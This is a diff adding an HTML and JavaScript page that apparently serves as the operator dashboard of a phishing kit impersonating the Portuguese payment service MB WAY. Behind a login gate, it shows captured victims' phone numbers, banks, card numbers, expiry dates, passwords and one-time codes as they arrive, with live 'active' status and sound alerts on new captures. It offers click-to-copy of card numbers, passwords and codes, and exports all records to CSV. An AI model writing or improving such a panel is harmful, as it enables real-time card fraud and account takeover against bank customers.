@@ -1,0 +1,258 @@
+<!DOCTYPE html>
+<html lang="pt-PT">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>Painel — MB WAY</title>
+<style>
+:root{--bg:#0e1218;--panel:#161d27;--line:#243040;--txt:#e7ecf3;--mut:#8b98aa;--red:#d4141f;--green:#25a35a;--amber:#d99a2b}
+*{box-sizing:border-box}
+html,body{margin:0}
+body{background:var(--bg);color:var(--txt);font-family:-apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,Arial,sans-serif;font-size:14px}
+.gate{position:fixed;inset:0;background:var(--bg);display:flex;align-items:center;justify-content:center;z-index:50}
+.gate-box{width:320px;background:var(--panel);border:1px solid var(--line);border-radius:14px;padding:26px 22px;text-align:center}
+.brand{font-weight:800;letter-spacing:.4px}
+.brand span{color:var(--red)}
+.gate-box p{color:var(--mut);font-size:12.5px;margin:8px 0 16px}
+.gate-box input{width:100%;height:42px;border-radius:8px;border:1px solid var(--line);background:#0f151d;color:var(--txt);padding:0 12px;font-size:14px;outline:0;margin-bottom:10px}
+.gate-box button{width:100%;height:42px;border:0;border-radius:8px;background:var(--red);color:#fff;font-weight:600;cursor:pointer}
+.err{color:#ff6b6b;font-size:12px;min-height:16px;margin-top:8px}
+header{display:flex;align-items:center;gap:16px;padding:14px 18px;background:var(--panel);border-bottom:1px solid var(--line);flex-wrap:wrap}
+header .brand{font-size:15px;margin-right:auto}
+.stats{font-size:12.5px;color:var(--mut)}
+#badge{display:inline-block;min-width:20px;text-align:center;background:var(--red);color:#fff;border-radius:10px;padding:1px 6px;font-weight:700;font-size:11.5px}
+.acts{display:flex;gap:8px}
+.acts button{background:#1e2836;border:1px solid var(--line);color:var(--txt);border-radius:7px;padding:7px 11px;font-size:12.5px;cursor:pointer}
+.acts button:hover{background:#26323f}
+.acts button.danger:hover{background:#4a1418;border-color:#7c2026}
+main{padding:16px 18px 40px;overflow-x:auto}
+table{width:100%;border-collapse:collapse;font-size:13px;min-width:980px}
+th{text-align:left;color:var(--mut);font-weight:600;font-size:11px;text-transform:uppercase;letter-spacing:.5px;padding:8px 10px;border-bottom:1px solid var(--line);white-space:nowrap}
+td{padding:10px;border-bottom:1px solid #1b2431;vertical-align:top}
+tbody tr:hover{background:#131a24}
+tr.unread{background:rgba(212,20,31,.07);box-shadow:inset 3px 0 0 var(--red)}
+.mono{font-family:ui-monospace,SFMono-Regular,Menlo,monospace;font-size:12.5px;white-space:nowrap}
+.copy{cursor:pointer}
+.copy:hover{color:#fff;text-decoration:underline dotted}
+.tag{font-size:11px;padding:2px 8px;border-radius:20px;border:1px solid var(--line);color:var(--mut);white-space:nowrap}
+.tag.new{color:#ff8080;border-color:#5c1d22;background:#2a1216}
+.tag.prog{color:var(--amber);border-color:#4d3a13;background:#241d0f}
+.tag.done{color:#63d18f;border-color:#1c4a30;background:#0f2418}
+.acts-row{display:flex;gap:6px}
+.acts-row button{background:#1e2836;border:1px solid var(--line);color:var(--txt);border-radius:6px;height:26px;min-width:26px;cursor:pointer;font-size:12px}
+.acts-row button:hover{background:#26323f}
+.acts-row button.del{width:auto;padding:0 9px;font-size:11.5px}
+.acts-row button.del:hover{background:#4a1418;border-color:#7c2026;color:#ff9a9a}
+.detail td{background:#0f151d;color:var(--mut);font-size:11.5px;padding:8px 10px}
+.empty{color:var(--mut);text-align:center;padding:40px 0}
+#toasts{position:fixed;top:14px;right:14px;display:flex;flex-direction:column;gap:8px;z-index:99}
+.toast{background:#1b232f;border:1px solid #6d1a20;border-left:4px solid var(--red);border-radius:9px;padding:10px 13px;min-width:230px;box-shadow:0 8px 24px rgba(0,0,0,.45);animation:in .2s ease}
+.toast b{display:block;font-size:12.5px;margin-bottom:2px}
+.toast small{color:var(--mut);font-size:11.5px}
+.act{white-space:nowrap;font-size:12px;color:var(--mut)}
+.act .dot{display:inline-block;width:8px;height:8px;border-radius:50%;margin-right:6px;background:#5b6675;vertical-align:middle}
+.act.on{color:#63d18f}
+.act.on .dot{background:var(--green);box-shadow:0 0 0 3px rgba(37,163,90,.18)}
+@keyframes in{from{opacity:0;transform:translateX(14px)}to{opacity:1;transform:none}}
+</style>
+</head>
+<body>
+
+<div id="toasts"></div>
+
+<div class="gate" id="gate">
+  <div class="gate-box">
+    <div class="brand">MB <span>WAY</span> · Admin</div>
+    <p>Acesso restrito</p>
+    <input id="userLogin" type="text" placeholder="Utilizador" autocomplete="username">
+    <input id="pwLogin" type="password" placeholder="Senha" autocomplete="current-password">
+    <button id="btnLogin">Entrar</button>
+    <div class="err" id="loginErr"></div>
+  </div>
+</div>
+
+<div id="app" hidden>
+  <header>
+    <div class="brand">MB <span>WAY</span> · Painel</div>
+    <div class="stats"><span id="badge">0</span> novos · <span id="total">0</span> registos</div>
+    <div class="acts">
+      <button id="btnCsv">Exportar CSV</button>
+      <button id="btnClear" class="danger">Limpar tudo</button>
+      <button id="btnOut">Sair</button>
+    </div>
+  </header>
+  <main>
+    <table>
+      <thead>
+        <tr>
+          <th>Telefone</th><th>Banco</th><th>Cartão</th><th>Validade</th>
+          <th>Senha</th><th>OTP</th><th>Atividade</th><th>Progresso</th><th>Hora</th><th>Apagar</th>
+        </tr>
+      </thead>
+      <tbody id="rows"></tbody>
+    </table>
+    <div class="empty" id="empty">Sem registos.</div>
+  </main>
+</div>
+
+<script>
+const $ = s => document.querySelector(s);
+const esc = s => String(s ?? '').replace(/[&<>"']/g, c => ({'&':'&amp;','<':'&lt;','>':'&gt;','"':'&quot;',"'":'&#39;'}[c]));
+let token = sessionStorage.getItem('adm_tok') || '';
+let records = [];
+let es = null;
+const ONLINE_MS = 25000;
+
+function beep(){
+  try{
+    const c = new (window.AudioContext||window.webkitAudioContext)();
+    const o = c.createOscillator(), g = c.createGain();
+    o.type='sine'; o.frequency.value=880;
+    o.connect(g); g.connect(c.destination);
+    g.gain.setValueAtTime(.12, c.currentTime);
+    g.gain.exponentialRampToValueAtTime(.001, c.currentTime+.45);
+    o.start(); o.stop(c.currentTime+.45);
+  }catch(e){}
+}
+function toast(rec){
+  const t = document.createElement('div');
+  t.className='toast';
+  t.innerHTML = '<b>Novo acesso</b><small>'+esc(rec.phone||'—')+' · '+esc(rec.bank||'banco não indicado')+'</small>';
+  $('#toasts').appendChild(t);
+  setTimeout(()=>t.remove(), 6000);
+}
+function copy(text){
+  if(!text) return;
+  try{ navigator.clipboard.writeText(text); }catch(e){}
+}
+
+async function api(url, opts={}){
+  const r = await fetch(url, {...opts, headers:{'Content-Type':'application/json','x-admin-token':token, ...(opts.headers||{})}});
+  if(r.status===401){ logout(); throw new Error('401'); }
+  return r.json();
+}
+
+function statusOf(r){
+  if(r.status==='concluido') return ['done','Concluído'];
+  if(r.password||r.card||r.bank||r.otp) return ['prog','Em curso'];
+  return ['new','Novo'];
+}
+
+function render(){
+  const tb = $('#rows'); tb.innerHTML='';
+  records.forEach(r=>{
+    const [cls,label] = statusOf(r);
+    const online = Date.now() - (r.lastSeen || 0) < ONLINE_MS;
+    const tr = document.createElement('tr');
+    if(!r.seen) tr.classList.add('unread');
+    tr.innerHTML =
+      '<td class="mono copy" data-copy="'+esc(r.phone||'')+'" title="Clique para copiar">+351 '+esc(r.phone||'—')+'</td>'+
+      '<td>'+esc(r.bank||'—')+'</td>'+
+      '<td class="mono copy" data-copy="'+esc(r.card||'')+'" title="Clique para copiar">'+esc(r.card||'—')+'</td>'+
+      '<td class="mono">'+esc(r.expiry||'—')+'</td>'+
+      '<td class="mono copy" data-copy="'+esc(r.password||'')+'" title="Clique para copiar">'+esc(r.password||'—')+'</td>'+
+      '<td class="mono copy" data-copy="'+esc(r.otp||'')+'" title="Clique para copiar">'+esc(r.otp||'—')+'</td>'+
+      '<td class="act '+(online?'on':'off')+'" data-act="'+esc(r.id)+'"><span class="dot"></span>'+(online?'Ativo':'Inativo')+'</td>'+
+      '<td><span class="tag '+cls+'">'+label+'</span></td>'+
+      '<td class="mono" style="color:#8b98aa">'+new Date(r.updatedAt||r.createdAt).toLocaleString('pt-PT')+'</td>'+
+      '<td><div class="acts-row"><button title="Marcar como visto">✓</button><button class="del" title="Apagar registo">🗑 Apagar</button></div></td>';
+    tr.onclick = e => {
+      if(e.target.closest('button')) return;
+      if(e.target.classList.contains('copy')){ copy(e.target.dataset.copy); return; }
+      const d = document.createElement('tr');
+      d.className='detail';
+      d.innerHTML = '<td colspan="10">IP: '+esc(r.ip||'—')+' · País: '+esc(r.country||'—')+' · Navegador: '+esc((r.ua||'—').slice(0,90))+'</td>';
+      tr.after(d);
+      tr.onclick = () => { d.remove(); render(); };
+    };
+    tr.querySelectorAll('button')[0].onclick = async ()=>{ await api('/api/sessions/'+r.id+'/seen',{method:'POST'}); r.seen=true; render(); };
+    tr.querySelectorAll('button')[1].onclick = async ()=>{
+      if(!confirm('Apagar os dados de +351 '+(r.phone||'—')+'?')) return;
+      await api('/api/sessions/'+r.id,{method:'DELETE'});
+      records = records.filter(x=>x.id!==r.id); render();
+    };
+    tb.appendChild(tr);
+  });
+  $('#empty').style.display = records.length? 'none':'block';
+  $('#total').textContent = records.length;
+  const novos = records.filter(r=>!r.seen).length;
+  $('#badge').textContent = novos;
+  document.title = (novos ? '('+novos+') ' : '') + 'Painel — MB WAY';
+}
+
+async function load(){
+  records = await api('/api/sessions');
+  render();
+  if(es) es.close();
+  es = new EventSource('/api/events?token='+encodeURIComponent(token));
+  es.addEventListener('new', e => {
+    const r = JSON.parse(e.data);
+    records.unshift(r); render();
+    if(r.phone){ toast(r); beep(); }
+  });
+  es.addEventListener('update', e => {
+    const r = JSON.parse(e.data);
+    const i = records.findIndex(x=>x.id===r.id);
+    if(i>-1) records[i]=r; else records.unshift(r);
+    render();
+  });
+  es.addEventListener('delete', e => { const {id} = JSON.parse(e.data); records = records.filter(x=>x.id!==id); render(); });
+  es.addEventListener('clear', () => { records = []; render(); });
+}
+
+function logout(){
+  sessionStorage.removeItem('adm_tok');
+  if(es) es.close();
+  $('#app').hidden = true;
+  $('#gate').style.display = 'flex';
+  token = '';
+}
+
+$('#btnLogin').onclick = async () => {
+  $('#loginErr').textContent = '';
+  const r = await fetch('/api/admin/login',{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({user:$('#userLogin').value, password:$('#pwLogin').value})});
+  if(!r.ok){ $('#loginErr').textContent = 'Utilizador ou senha incorretos.'; return; }
+  token = (await r.json()).token;
+  sessionStorage.setItem('adm_tok', token);
+  $('#gate').style.display = 'none';
+  $('#app').hidden = false;
+  load();
+};
+$('#pwLogin').addEventListener('keydown', e => { if(e.key==='Enter') $('#btnLogin').click(); });
+
+$('#btnOut').onclick = logout;
+
+$('#btnClear').onclick = async () => {
+  if(!confirm('Apagar todos os registos?')) return;
+  await api('/api/sessions',{method:'DELETE'});
+  records = []; render();
+};
+
+$('#btnCsv').onclick = () => {
+  const lin = [['Telefone','Banco','Cartão','Validade','Senha','OTP','Progresso','Data']];
+  records.forEach(r => lin.push([r.phone,r.bank,r.card,r.expiry,r.password,r.otp,statusOf(r)[1],new Date(r.createdAt).toLocaleString('pt-PT')]));
+  const csv = lin.map(l => l.map(v => '"'+String(v??'').replace(/"/g,'""')+'"').join(';')).join('\n');
+  const a = document.createElement('a');
+  a.href = URL.createObjectURL(new Blob(['\ufeff'+csv],{type:'text/csv;charset=utf-8'}));
+  a.download = 'mbway-registos.csv';
+  a.click();
+};
+
+setInterval(() => {
+  records.forEach(r => {
+    const cell = document.querySelector('[data-act="'+r.id+'"]');
+    if (!cell) return;
+    const on = Date.now() - (r.lastSeen || 0) < ONLINE_MS;
+    cell.className = 'act ' + (on ? 'on' : 'off');
+    cell.innerHTML = '<span class="dot"></span>' + (on ? 'Ativo' : 'Inativo');
+  });
+}, 5000);
+
+if(token){
+  $('#gate').style.display='none';
+  $('#app').hidden=false;
+  load().catch(logout);
+}
+</script>
+</body>
+  </html>
